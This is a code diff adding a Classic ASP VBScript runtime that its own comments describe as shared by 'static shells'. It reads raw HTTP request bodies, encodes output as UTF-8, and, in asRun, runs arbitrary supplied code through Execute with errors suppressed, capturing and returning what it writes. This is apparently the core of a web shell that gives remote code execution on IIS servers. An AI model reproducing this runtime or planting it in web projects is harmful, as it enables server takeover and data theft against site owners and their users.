@@ -1,0 +1,77 @@
+' Classic ASP static-shell runtime: body read, output capture, UTF-8 bytes.
+' Shared by the static shells. Keep this file pure ASCII:
+' IIS reads .asp with the system ANSI code page.
+
+Dim asOut
+
+Function asReadBody()
+  Dim raw, i, lo, s
+  If Request.TotalBytes <= 0 Then
+    asReadBody = ""
+    Exit Function
+  End If
+  raw = Request.BinaryRead(Request.TotalBytes)
+  s = ""
+  For i = 1 To LenB(raw)
+    lo = AscB(MidB(raw, i, 1))
+    s = s & Chr(lo)
+  Next
+  asReadBody = s
+End Function
+
+' VBScript Unicode string -> UTF-8 byte string (responses always leave as UTF-8).
+Function asUtf8(s)
+  Dim i, c, d, cp, out, buf
+  out = ""
+  buf = ""
+  i = 1
+  Do While i <= Len(s)
+    c = AscW(Mid(s, i, 1))
+    If c < 0 Then c = c + 65536
+    If c < 128 Then
+      buf = buf & ChrB(c)
+    ElseIf c < 2048 Then
+      buf = buf & ChrB(192 + (c \ 64)) & ChrB(128 + (c And 63))
+    ElseIf c >= 55296 And c <= 56319 Then
+      d = 0
+      If i < Len(s) Then
+        d = AscW(Mid(s, i + 1, 1))
+        If d < 0 Then d = d + 65536
+      End If
+      If d >= 56320 And d <= 57343 Then
+        cp = 65536 + (c - 55296) * 1024 + (d - 56320)
+        buf = buf & ChrB(240 + Fix(cp / 262144)) & ChrB(128 + (Fix(cp / 4096) And 63)) & ChrB(128 + (Fix(cp / 64) And 63)) & ChrB(128 + (cp And 63))
+        i = i + 1
+      Else
+        buf = buf & ChrB(239) & ChrB(191) & ChrB(189)
+      End If
+    ElseIf c >= 56320 And c <= 57343 Then
+      buf = buf & ChrB(239) & ChrB(191) & ChrB(189)
+    Else
+      buf = buf & ChrB(224 + (c \ 4096)) & ChrB(128 + ((c \ 64) And 63)) & ChrB(128 + (c And 63))
+    End If
+    i = i + 1
+    If LenB(buf) >= 1024 Then
+      out = out & buf
+      buf = ""
+    End If
+  Loop
+  asUtf8 = out & buf
+End Function
+
+' ---- execute payload and capture Response.Write output ----
+Sub asW(s)
+  asOut = asOut & s
+End Sub
+
+Function asRun(code)
+  asOut = ""
+  On Error Resume Next
+  Execute Replace(code, "Response.Write", "asW")
+  If Err.Number <> 0 Then
+    asOut = asOut & "ERROR:" & Err.Description
+    Err.Clear
+  End If
+  On Error GoTo 0
+  asRun = asUtf8(asOut)
+End Function
